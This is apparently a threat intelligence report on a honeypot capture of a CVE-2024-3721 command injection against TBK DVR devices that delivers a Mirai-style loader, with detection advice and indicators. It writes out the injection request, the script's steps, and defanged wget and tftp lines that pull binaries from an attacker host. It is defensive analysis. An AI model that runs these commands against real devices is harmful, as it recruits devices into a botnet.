@@ -1,0 +1,132 @@
+2026-12-29 (Tuesday): TBK DVR Command Injection (CVE-2024-3721) Delivering a Multi-Architecture Loader
+
+AUTHORS:
+
+- Will Thomas @BushidoToken
+
+REFERENCES:
+
+- https://nvd.nist.gov/vuln/detail/CVE-2024-3721
+- https://github.com/netsecfish/tbk_dvr_command_injection
+- https://securelist.com/mirai-botnet-variant-targets-dvr-devices-with-cve-2024-3721/116742/
+- https://ipinfo.io/104.233.0.65
+
+NOTES:
+
+- On 2026-12-29 at 13:42:39 UTC, a honeypot received two HTTP connections from 104.233.0.65, about 93 ms apart
+- The first carried a 330-byte text body. The second was a request attempting command injection via /device.rsp
+- The request path and parameter match CVE-2024-3721, affecting TBK DVR-4104 and DVR-4216 devices
+- The injected shell script identifies the CPU architecture, then tries to download a matching binary over HTTP, with TFTP as a fallback
+- Source IP 104.233.0.65 is announced by OVH SAS (AS16276) and geolocated to France (IPinfo Lite)
+- Payload host: bga7ur4ha.silverlakewatch[.]net
+- The behaviour is consistent with a Mirai-style IoT botnet loader (assessed: per-architecture binaries under /bins/ and a TFTP fallback). No sample was obtained, so the family is not confirmed
+- Scope: two log entries (one HTTP request, one file record). The request entry is truncated, so commands after the download step were not observed
+- Key pivot: the payload domain and the /bins/<arch> path
+
+INFRASTRUCTURE FEATURES:
+
+- Source IP 104.233.0.65: AS16276, OVH SAS (ovhcloud[.]com), France (IPinfo Lite, queried 2026-12-29)
+  -- OVH is a hosting provider; this does not show who controls the host
+  -- VPN, proxy and residential proxy status were not checked
+- Payload is requested by hostname rather than by bare IP address
+- The subdomain label "bga7ur4ha" appears randomly generated (assessed: no readable word or pattern)
+- The same hostname serves both HTTP (port 80) and TFTP requests in the script. Whether either service was live was not tested
+- Binaries are named after the architecture, under the /bins/ directory on HTTP
+- No link between the source IP 104.233.0.65 and the payload host is established. The source may be a compromised device or a dedicated scanner
+
+DETAILS:
+
+Initial Access:
+
+- 13:42:39.661 UTC (source port 46162): 104.233.0.65 sent a 330-byte body, typed as text/plain, to port 80
+  -- the body was not available for this report, and its request line and method are unknown
+  -- it was likely part of the same activity (assessed: same source and target port, 93 ms before the exploit request)
+  -- it may be a POST form of the same exploit (assessed, low confidence: the public reporting describes POST)
+- 13:42:39.754 UTC (source port 46172): the exploit request below
+- GET request to port 80, targeting /device.rsp with opt=sys and cmd=___S_O_S_T_R_E_A_MAX___
+- Public reporting from Kaspersky and the NVD-linked proof of concept describes this endpoint. Kaspersky observed it being exploited with POST requests; this attempt used GET
+
+Exploitation:
+
+- The mdb parameter starts with ";" to break out into a shell command
+- trap '' HUP: ignores the hangup signal, so the script can keep running if the parent session closes
+- cd /tmp: moves to a commonly writable directory
+- uname -m: reads the CPU architecture and normalises it:
+  -- i386, i486, i586 and i686 become i686
+  -- armv4*, armv5*, armv6*, armv7* become armv4l, armv5l, armv6l, armv7l
+  -- any other value is used unchanged
+
+Payload Retrieval:
+
+- Primary: wget -q -O .u hxxp://bga7ur4ha.silverlakewatch[.]net:80/bins/<arch>
+  -- saved quietly as a hidden file named .u
+- Fallback, if wget fails: tftp -g -r <arch> bga7ur4ha.silverlakewatch[.]net
+  -- requests a file named after the architecture
+
+Execution:
+
+- Not observed. The log ends after the download commands
+
+DETECTION AND MITIGATION:
+
+- Alert on requests to /device.rsp containing ___S_O_S_T_R_E_A_MAX___ with shell characters in mdb or mdc
+- Alert on embedded devices resolving silverlakewatch[.]net or making outbound TFTP connections
+- Do not expose DVR management interfaces to the internet. Replace or isolate devices that cannot be updated
+
+INFRASTRUCTURE MAP:
+
+   Source: 104.233.0.65 (FR)
+   OVH SAS (AS16276)
+      |
+      |  GET /device.rsp (CVE-2024-3721)
+      v
+   Target DVR web interface (honeypot)
+      |
+      +--> wget, TCP/80
+      |      bga7ur4ha.silverlakewatch[.]net/bins/<arch>
+      |
+      +--> tftp (fallback)
+             bga7ur4ha.silverlakewatch[.]net  <arch>
+
+INDICATORS:
+
+IP ADDRESSES:
+
+Exploitation source, hosted on OVH SAS (AS16276), France:
+- 104.233.0.65 - sent the exploit request on 2026-12-29
+
+DOMAINS:
+
+- silverlakewatch[.]net - parent domain of the payload host (ownership and reputation not verified)
+
+ADDITIONAL INDICATORS (SUBDOMAINS):
+
+- bga7ur4ha.silverlakewatch[.]net - payload host (HTTP and TFTP)
+
+URIS:
+
+Exploit request (truncated in the log):
+- /device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=;<shell script> - CVE-2024-3721 injection attempt
+
+Payload URLs:
+- hxxp://bga7ur4ha.silverlakewatch[.]net:80/bins/<arch> - observed URL template
+- hxxp://bga7ur4ha.silverlakewatch[.]net:80/bins/i686 - derived from the script
+- hxxp://bga7ur4ha.silverlakewatch[.]net:80/bins/armv4l - derived from the script
+- hxxp://bga7ur4ha.silverlakewatch[.]net:80/bins/armv5l - derived from the script
+- hxxp://bga7ur4ha.silverlakewatch[.]net:80/bins/armv6l - derived from the script
+- hxxp://bga7ur4ha.silverlakewatch[.]net:80/bins/armv7l - derived from the script
+
+FILE HASHES:
+
+HTTP request body from 104.233.0.65 (330 bytes, not a malware binary):
+- MD5: af7bf5db6ce6967978c7f52081d6b974
+- SHA1: ec36fd5edf45da34749dd186a84b512e160ba799
+- SHA256: b2b3db89c4e3495309e6fb90cdd69ce4a90b5823644ce886a3cf281c34965b36
+
+PIVOTS:
+
+- AS16276 (OVH SAS) - source network; a large shared provider, so not useful for blocking or attribution on its own
+- "/bins/" with architecture file names - links payload hosting; common to many IoT botnets, so not attribution on its own
+- "-O .u" in wget commands - links requests using the same output file name
+- "trap '' HUP;cd /tmp;A=$(uname -m)" - links requests reusing this script opening
+- silverlakewatch[.]net - search passive DNS and certificate logs for other subdomains
